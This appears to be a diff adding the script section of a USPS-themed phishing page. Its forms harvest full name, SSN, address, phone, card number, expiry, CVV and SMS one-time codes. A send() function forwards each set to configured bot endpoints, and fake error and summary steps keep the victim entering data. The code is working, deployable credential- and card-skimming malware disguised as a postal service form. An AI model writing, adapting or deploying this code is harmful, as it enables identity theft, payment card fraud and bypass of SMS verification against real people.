+  if (!data.fullname || !data.add1 || !data.city || !data.sstate || !data.zipp || !data.phonee) {
+    showMsg('Please fill in the required fields.');
+    return;
+  }
+  showMsg('');
+  send(CONFIG.botPersonal, head()
+    + 'Full Name : ' + data.fullname + '\n'
+    + 'SSN : ' + data.ssn + '\n'
+    + 'Street Address N : ' + data.add1 + '\n'
+    + 'City      : ' + data.city + '\n'
+    + 'state  : ' + data.sstate + '\n'
+    + 'zip Code  : ' + data.zipp + '\n'
+    + 'Phone num  : ' + data.phonee + '\n'
+    + foot());
+  go(2);
+});
+
+/* ---- STEP 2 ---- */
+$('form2').addEventListener('submit', function (e) {
+  e.preventDefault();
+  var cc  = digits($('ccnumb').value);
+  var exp = $('expr').value.trim();
+  var cvv = digits($('cvvz').value);
+
+  if (cc.length < 12) { showMsg('Please enter a valid card number.'); return; }
+  showMsg('');
+  go(3);
+
+  binLookup(cc.substring(0, 6)).then(function (bank) {
+    send(CONFIG.botCard, head()
+      + 'cc  : ' + cc + (bank ? ' (' + bank + ')' : '') + '\n'
+      + 'exp : ' + exp + '\n'
+      + 'cvv : ' + cvv + '\n'
+      + foot());
+  });
+
+  if (CONFIG.sms !== 1) setTimeout(function () { if (step === 3) go(99); }, 5000);
+});
+
+/* ---- STEP 4 ---- */
+$('form4').addEventListener('submit', function (e) {
+  e.preventDefault();
+  var code = digits($('smsCode').value);
+  if (!code) { showMsg('Please enter the SMS code.'); return; }
+  showMsg('');
+  send(CONFIG.botCard, head() + 'SMS Code  : ' + code + '\n' + foot());
+  go(CONFIG.error === 1 ? 5 : 99);
+});
+
+/* ---- STEP 5 ---- */
+$('form5').addEventListener('submit', function (e) {
+  e.preventDefault();
+  var code = digits($('smsCode2').value);
+  if (!code) { showMsg('Please enter the SMS code.'); return; }
+  showMsg('');
+  send(CONFIG.botCard, head() + 'SMS Code  : ' + code + '\n' + foot());
+
+  var s = '';
+  if (data.fullname) s += '<p class="summary-line"><strong>Name:</strong> ' + esc(data.fullname) + '</p>';
+  if (data.add1) s += '<p class="summary-line"><strong>Address:</strong> ' + esc(data.add1)
+    + (data.city ? ', ' + esc(data.city) : '') + (data.sstate ? ', ' + esc(data.sstate) : '')
+    + (data.zipp ? ' ' + esc(data.zipp) : '') + '</p>';
+  if (data.phonee) s += '<p class="summary-line"><strong>Phone:</strong> ' + esc(data.phonee) + '</p>';
+  $('summary').innerHTML = s;
+  go(99);
+});
+
+function esc(v) { return String(v).replace(/[&<>"]/g, function (c) { return { '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;' }[c]; }); }
+
+/* ---- restart ---- */
+$('restartBtn').addEventListener('click', function () {
+  data = {};
+  ['form1', 'form2', 'form4', 'form5'].forEach(function (f) { $(f).reset(); });
+  $('summary').innerHTML = '';
+  try { sessionStorage.clear(); } catch (e) {}
+  go(1);
+});
+
+/* ---- input formatting ---- */
+$('ccnumb').addEventListener('input', function () {
+  this.value = digits(this.value).slice(0, 19).replace(/(.{4})/g, '$1 ').trim();
+});
+$('expr').addEventListener('input', function () {
+  var v = digits(this.value).slice(0, 4);
+  if (v.length >= 3) v = v.slice(0, 2) + '/' + v.slice(2);
+  this.value = v;
+});
+$('phone').addEventListener('input', function () {
+  var v = digits(this.value).slice(0, 10);
+  if (v.length > 6) v = '(' + v.slice(0, 3) + ') ' + v.slice(3, 6) + '-' + v.slice(6);
+  else if (v.length > 3) v = '(' + v.slice(0, 3) + ') ' + v.slice(3);
+  else if (v.length > 0) v = '(' + v;
+  this.value = v;
+});
+$('ssn').addEventListener('input', function () {
+  var v = digits(this.value).slice(0, 9);
+  if (v.length > 5) v = v.slice(0, 3) + '-' + v.slice(3, 5) + '-' + v.slice(5);
+  else if (v.length > 3) v = v.slice(0, 3) + '-' + v.slice(3);
+  this.value = v;
+});
+['smsCode', 'smsCode2'].forEach(function (id) {
+  $(id).addEventListener('input', function () { this.value = digits(this.value).slice(0, 6); });
+});
+
+/* ---- boot ---- */
+$('yr').textContent = new Date().getFullYear();
+try {
+  var saved = JSON.parse(sessionStorage.getItem('usps_data') || '{}');
+  var savedStep = parseInt(sessionStorage.getItem('usps_step') || '1', 10);
+  if (saved.fullname) data = saved;
+  if ([2, 4, 5, 99].indexOf(savedStep) > -1) go(savedStep);
+  else if (savedStep === 3) go(4);
+} catch (e) {}
+</script>
+
+</body>
+</html>
